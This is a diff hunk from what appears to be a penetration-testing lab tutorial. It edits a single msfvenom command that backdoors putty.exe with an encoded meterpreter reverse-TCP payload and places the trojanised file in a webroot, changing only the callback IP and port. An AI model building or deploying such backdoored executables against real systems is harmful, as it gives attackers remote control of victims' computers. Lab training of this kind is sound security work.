@@ -322,7 +322,7 @@ echo -e "search cyber.local\nnameserver 10.0.17.2\nnameserver 8.8.8.8" | sudo te
 #### Back on track:
 * Next, we use `msfvenom` to inject a `meterpreter` reverse payload into our executable, encode it 3 times using `shikata_ga_nai` and save the backdoored file into our webroot directory:
 ```
-sudo msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/reverse_tcp lhost=192.168.1.101 lport=4444 -e x86/shikata_ga_nai -i 3 -b "\x00" -f exe -o puttyX.exe
+sudo msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/reverse_tcp lhost=10.0.17.25 lport=5555 -e x86/shikata_ga_nai -i 3 -b "\x00" -f exe -o puttyX.exe
 ```
 
 
